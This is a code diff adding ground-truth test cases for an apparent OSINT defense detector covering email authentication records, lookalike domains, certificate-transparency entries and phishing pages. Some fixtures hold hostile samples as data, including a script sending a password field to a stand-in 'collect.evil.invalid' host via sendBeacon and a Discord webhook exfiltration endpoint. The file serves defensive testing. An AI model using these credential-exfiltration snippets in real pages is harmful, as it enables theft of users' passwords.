@@ -5902,6 +5902,356 @@ TRAPS.extend([
 
 
 
+
+# ------------------------------------------------------- Wave 12 D4 push
+# osint_defense was the closest lane to D4 (71 planted, live DNS/CT).
+# This block plants the new offline discovery organ (seed-corpus asset
+# discovery + permutation-watchlist intersection), snapshot
+# differential proof, page/DNS detector gaps, and the four catalog
+# checks that had no GT expectation (spf-missing, spf-too-many-lookups,
+# spf-lookup-headroom, email-address-exposure).  Fixture values differ
+# from the unit-test fixtures (different brand/shapes) so GT measures
+# the detector, not memorised strings.  33 planted: 71 -> 104.
+
+
+def _osint_diff(baseline, current, owned=("northwind.example",)):
+    from app.osint_defense import analyze_osint_differential
+    return lambda: analyze_osint_differential(
+        baseline, current, owned_domains=list(owned))[0]
+
+
+_W12_NW_DNS_STRONG = {
+    "domain": "northwind.example", "inventory_complete": True,
+    "records": [
+        {"type": "MX", "name": "northwind.example",
+         "value": "10 mail.northwind.example"},
+        {"type": "TXT", "name": "northwind.example",
+         "value": "v=spf1 include:_spf.northwind.example -all"},
+        {"type": "TXT", "name": "_dmarc.northwind.example",
+         "value": "v=DMARC1; p=reject; pct=100; "
+                  "rua=mailto:dmarc@northwind.example"},
+        {"type": "TXT", "name": "nw1._domainkey.northwind.example",
+         "value": "v=DKIM1; k=rsa; p=" + "B" * 400},
+        {"type": "TXT", "name": "_mta-sts.northwind.example",
+         "value": "v=STSv1; id=7"},
+        {"type": "TXT", "name": "_smtp._tls.northwind.example",
+         "value": "v=TLSRPTv1; rua=mailto:tls@northwind.example"},
+    ],
+    "mta_sts_policy": "version: STSv1\nmode: enforce\n"
+                      "mx: mail.northwind.example\nmax_age: 604800",
+}
+
+_W12_DIFF_BASE = {
+    "ct_entries": [{"common_name": "www.northwind.example",
+                    "name_value": "www.northwind.example"}],
+    "texts": ["https://www.northwind.example/ "
+              "https://assets.vendor-cdn.example/app.js"],
+    "dns": _W12_NW_DNS_STRONG,
+}
+_W12_DIFF_CURRENT = {
+    "ct_entries": [
+        {"common_name": "www.northwind.example",
+         "name_value": "www.northwind.example"},
+        {"common_name": "northwind-secure.example",
+         "name_value": "northwind-secure.example"},
+        {"common_name": "grafana.northwind.example",
+         "name_value": "grafana.northwind.example"},
+    ],
+    "texts": ["https://www.northwind.example/ "
+              "https://assets.vendor-cdn.example/app.js "
+              "https://pixel.newtracker.example/t.js"],
+    "dns": {
+        "domain": "northwind.example", "inventory_complete": True,
+        "records": [
+            {"type": "MX", "name": "northwind.example",
+             "value": "10 mail.northwind.example"},
+            {"type": "CNAME", "name": "promo.northwind.example",
+             "value": "northwind-promo.s3.amazonaws.com"},
+            {"type": "TXT", "name": "northwind.example",
+             "value": "v=spf1 include:_spf.northwind.example ~all"},
+            {"type": "TXT", "name": "_dmarc.northwind.example",
+             "value": "v=DMARC1; p=none; pct=50; "
+                      "rua=mailto:dmarc@northwind.example"},
+            {"type": "TXT", "name": "_mta-sts.northwind.example",
+             "value": "v=STSv1; id=8"},
+        ],
+        "mta_sts_policy": "version: STSv1\nmode: testing\n"
+                          "mx: mail.northwind.example\nmax_age: 604800",
+    },
+}
+
+PLANTED.extend([
+    PlantedCase("osint_defense", "wave12-discovery-corpus",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "corpus": {
+                        "ct_entries": [
+                            {"common_name": "vault.northwind.example",
+                             "name_value": "vault.northwind.example\n"
+                                           "*.northwind.example"},
+                            {"common_name": "northwind-secure.example",
+                             "name_value": "northwind-secure.example"},
+                        ],
+                        "texts": [
+                            "mirror https://cdn.evil.invalid/northwind/"
+                            "verify and http://northwind.example/login "
+                            "hook https://discord.com/api/webhooks/123/"
+                            "FAKEFAKEFAKE plus www.northwind.example"],
+                    }}),
+                tuple(_exp(cid) for cid in (
+                    "discovered-lookalike-domain",
+                    "discovered-sensitive-subdomain",
+                    "discovered-wildcard-san",
+                    "discovered-brand-on-foreign-host",
+                    "discovered-exfil-endpoint-in-corpus",
+                    "discovered-cleartext-brand-url"))),
+    PlantedCase("osint_defense", "wave12-discovery-dns",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "corpus": {"dns": {
+                        "domain": "northwind.example",
+                        "inventory_complete": True,
+                        "records": [
+                            {"type": "CNAME",
+                             "name": "help.northwind.example",
+                             "value": "northwind.zendesk.com"},
+                            {"type": "CNAME",
+                             "name": "legacy.northwind.example",
+                             "value": "retired.northwind.example"},
+                            {"type": "A", "name": "*.northwind.example",
+                             "value": "203.0.113.20"},
+                            {"type": "MX", "name": "northwind.example",
+                             "value": "10 mail-alias.northwind.example"},
+                            {"type": "CNAME",
+                             "name": "mail-alias.northwind.example",
+                             "value": "mail.northwind.example"},
+                            {"type": "A", "name": "mail.northwind.example",
+                             "value": "203.0.113.21"},
+                            {"type": "MX",
+                             "name": "northwind-login.example",
+                             "value": "10 mx.northwind-login.example"},
+                            {"type": "TXT",
+                             "name": "northwind-login.example",
+                             "value": "v=spf1 -all"},
+                        ]}}}),
+                tuple(_exp(cid) for cid in (
+                    "discovered-takeover-prone-cname",
+                    "discovered-lookalike-mail-capable",
+                    "dns-dangling-cname",
+                    "dns-wildcard-record",
+                    "mx-points-to-cname"))),
+    PlantedCase("osint_defense", "wave12-differential-snapshots",
+                _osint_diff(_W12_DIFF_BASE, _W12_DIFF_CURRENT),
+                tuple(_exp(cid) for cid in (
+                    "diff-new-lookalike-domain",
+                    "diff-new-sensitive-subdomain",
+                    "diff-new-takeover-prone-cname",
+                    "diff-new-third-party-dependency",
+                    "diff-dmarc-regression",
+                    "diff-spf-regression",
+                    "diff-dkim-selector-removed",
+                    "diff-mta-sts-regression"))),
+    PlantedCase("osint_defense", "wave12-diff-became-mail-capable",
+                _osint_diff(
+                    {"texts": ["https://northwind-verify.example/ "
+                               "parked"]},
+                    {"texts": ["https://northwind-verify.example/"],
+                     "dns": {"records": [
+                         {"type": "MX",
+                          "name": "northwind-verify.example",
+                          "value": "10 mx.northwind-verify.example"}]}}),
+                (_exp("diff-lookalike-became-mail-capable", "HIGH"),)),
+    PlantedCase("osint_defense", "wave12-page-harvest-shapes",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "pages": [
+                        {"name": "a.html", "host": "northwind.example",
+                         "html": '<form action="data:text/html;base64,'
+                                 'PHNjcmlwdD4=" method="post">'
+                                 '<input type="password" name="p">'
+                                 "</form>"},
+                        {"name": "b.html", "host": "northwind.example",
+                         "html": '<input type="password" id="pw">'
+                                 "<script>navigator.sendBeacon("
+                                 '"https://collect.evil.invalid/beacon",'
+                                 "document.getElementById('pw').value)"
+                                 "</script>"},
+                        {"name": "c.html", "host": "northwind.example",
+                         "html": '<meta http-equiv="refresh" content="'
+                                 "0;url=https://northwind-login.example/"
+                                 'verify"><form action="/login" '
+                                 'method="post"><input type="password" '
+                                 'name="p"></form>'},
+                    ]}),
+                tuple(_exp(cid) for cid in (
+                    "credential-form-javascript-action",
+                    "credential-input-exfil-script",
+                    "credential-page-meta-refresh-external"))),
+    PlantedCase("osint_defense", "wave12-mta-mx-mismatch-caa",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "dns": {
+                        "domain": "northwind.example",
+                        "inventory_complete": True,
+                        "mta_sts_policy": "version: STSv1\nmode: enforce\n"
+                                          "mx: mx.other-provider.example\n"
+                                          "max_age: 604800",
+                        "records": [
+                            {"type": "MX", "name": "northwind.example",
+                             "value": "10 mail.northwind.example"},
+                            {"type": "TXT", "name": "northwind.example",
+                             "value": "v=spf1 -all"},
+                            {"type": "CAA", "name": "northwind.example",
+                             "value": "0 issue digicert.com"},
+                        ]}}),
+                (_exp("mta-sts-mx-mismatch", "MEDIUM"),
+                 _exp("caa-malformed", "LOW"))),
+    PlantedCase("osint_defense", "wave12-spf-missing",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "dns": {
+                        "domain": "northwind.example",
+                        "inventory_complete": True,
+                        "records": [
+                            {"type": "MX", "name": "northwind.example",
+                             "value": "10 mail.northwind.example"},
+                            {"type": "TXT",
+                             "name": "_dmarc.northwind.example",
+                             "value": "v=DMARC1; p=reject; "
+                                      "rua=mailto:d@northwind.example"},
+                            {"type": "TXT",
+                             "name": "nw1._domainkey.northwind.example",
+                             "value": "v=DKIM1; k=rsa; p=" + "B" * 400},
+                        ]}}),
+                (_exp("spf-missing", "MEDIUM"),)),
+    PlantedCase("osint_defense", "wave12-spf-too-many-lookups",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "dns": {
+                        "domain": "northwind.example",
+                        "inventory_complete": True,
+                        "records": [
+                            {"type": "MX", "name": "northwind.example",
+                             "value": "10 mail.northwind.example"},
+                            {"type": "TXT", "name": "northwind.example",
+                             "value": "v=spf1 " + " ".join(
+                                 f"include:_spf{i}.vendor.example"
+                                 for i in range(11)) + " -all"},
+                        ]}}),
+                (_exp("spf-too-many-lookups", "MEDIUM"),)),
+    PlantedCase("osint_defense", "wave12-spf-lookup-headroom",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "dns": {
+                        "domain": "northwind.example",
+                        "inventory_complete": True,
+                        "records": [
+                            {"type": "MX", "name": "northwind.example",
+                             "value": "10 mail.northwind.example"},
+                            {"type": "TXT", "name": "northwind.example",
+                             "value": "v=spf1 " + " ".join(
+                                 f"include:_spf{i}.vendor.example"
+                                 for i in range(8)) + " -all"},
+                        ]}}),
+                (_exp("spf-lookup-headroom", "LOW"),)),
+    PlantedCase("osint_defense", "wave12-email-address-exposure",
+                _osint({"texts": [
+                    " ".join(
+                        f"person{i}@vendor{i}.example"
+                        for i in range(12)) +
+                    " first.last@northwind.example "
+                    "flast@northwind.example f_last@northwind.example"]}),
+                (_exp("email-address-exposure", "LOW"),)),
+    PlantedCase("osint_defense", "wave12-watchlist-keyboard-hit",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "corpus": {"texts": [
+                        "seen in log: https://morthwind.example/"]}}),
+                (_exp("discovered-lookalike-domain"),)),
+    PlantedCase("osint_defense", "wave12-watchlist-homoglyph-hit",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "corpus": {"texts": [
+                        "seen in log: https://n0rthwind.example/"]}}),
+                (_exp("discovered-lookalike-domain", "HIGH"),)),
+    PlantedCase("osint_defense", "wave12-lookalike-tld-transposition",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "candidate_domains": ["northwind.exampel"]}),
+                (_exp("domain-lookalike", "HIGH"),)),
+    PlantedCase("osint_defense", "wave12-lookalike-owned-as-subdomain",
+                _osint({
+                    "owned_domains": ["northwind.example"],
+                    "candidate_domains": [
+                        "northwind.example.evil.invalid"]}),
+                (_exp("domain-lookalike", "HIGH"),)),
+])
+
+CLEAN.extend([
+    CleanCase("osint_defense", "wave12-discovery-clean-corpus",
+              _osint({
+                  "owned_domains": ["northwind.example"],
+                  "corpus": {
+                      "ct_entries": [
+                          {"common_name": "www.northwind.example",
+                           "name_value": "www.northwind.example\n"
+                                         "northwind.example"}],
+                      "texts": ["https://www.northwind.example/about "
+                                "https://docs.partner-vendor.example/"],
+                      "dns": _W12_NW_DNS_STRONG,
+                  }})),
+    CleanCase("osint_defense", "wave12-differential-identical",
+              _osint_diff(_W12_DIFF_BASE, _W12_DIFF_BASE)),
+])
+
+TRAPS.extend([
+    TrapCase("osint_defense", "wave12-corpus-own-and-partner-hosts",
+             _osint({
+                 "owned_domains": ["northwind.example"],
+                 "corpus": {"texts": [
+                     "https://login.northwind.example/ "
+                     "https://mail.northwind.example/ "
+                     "https://support.partner-vendor.example/help "
+                     "contact support@northwind.example"]}}),
+             note="own login/mail subdomains and a partner host are "
+                  "not impersonation"),
+    TrapCase("osint_defense", "wave12-differential-improvement",
+             _osint_diff(_W12_DIFF_CURRENT, _W12_DIFF_BASE),
+             note="auth strengthening between snapshots is not a "
+                  "regression"),
+    TrapCase("osint_defense", "wave12-page-js-search-refresh-owned",
+             _osint({
+                 "owned_domains": ["northwind.example"],
+                 "pages": [{"name": "search.html",
+                            "host": "northwind.example",
+                            "html": '<meta http-equiv="refresh" '
+                                    'content="5;url=https://www.'
+                                    'northwind.example/home">'
+                                    '<form action="javascript:void(0)">'
+                                    '<input type="text" name="q">'
+                                    "</form>"}]}),
+             note="script action without a credential field; refresh "
+                  "stays on the owned domain"),
+    TrapCase("osint_defense", "wave12-mta-wildcard-mx-quoted-caa",
+             _osint({
+                 "owned_domains": ["northwind.example"],
+                 "dns": dict(
+                     _W12_NW_DNS_STRONG,
+                     mta_sts_policy="version: STSv1\nmode: enforce\n"
+                                    "mx: *.northwind.example\n"
+                                    "max_age: 604800",
+                     records=list(_W12_NW_DNS_STRONG["records"]) + [
+                         {"type": "CAA", "name": "northwind.example",
+                          "value": '0 issue "letsencrypt.org"'},
+                         {"type": "CAA", "name": "northwind.example",
+                          "value": '0 iodef '
+                                   '"mailto:security@northwind.example"'},
+                     ])}),
+             note="wildcard MTA-STS mx pattern matches the MX host; "
+                  "CAA values quoted"),
+])
+
+
 MODULES = [c.module for c in PLANTED]
 
 
